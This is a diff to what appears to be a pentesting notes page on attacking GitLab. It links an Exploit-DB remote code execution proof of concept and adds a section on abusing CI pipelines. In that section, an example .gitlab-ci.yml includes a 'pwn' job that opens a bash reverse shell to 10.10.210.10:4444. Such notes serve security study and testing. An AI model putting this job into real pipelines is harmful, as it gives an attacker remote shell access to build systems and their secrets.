@@ -42,7 +42,27 @@
                 <h3>Gitlab 13.10.2 - Remote code execution</h3>
                 <ul>
                     <p>Here you can find an exploit which you can use in case you have a valid user to gain a reverse shell. It affects versions prior to 13.10.3 <a class="notion-link" href="https://www.exploit-db.com/exploits/49951">PoC</a></p>
-                </ul>    
+                </ul>  
+                
+                <h3>Gitlab pipelines</h3>
+                <ul>
+                    <p>Gitlab pipelines can be exploited by modifying the <b>.gitlab-ci.yml</b> file to include malicious code that will be executed in the CI/CD environment.</p>
+                    <p>Here goes an example</p>
+                    <pre><code class="language-bash">before_script:
+  - python3 --version  # For debugging
+
+test:
+  script:
+    - echo "Tests go here - this should work now?"
+
+run:
+  script:
+    - echo "Insert something useful here"
+
+pwn:
+  script:
+    - 'bash -c "bash -i >& /dev/tcp/10.10.210.10/4444 0>&1"'</code></pre>
+                    </ul>
             </ul>
             
 
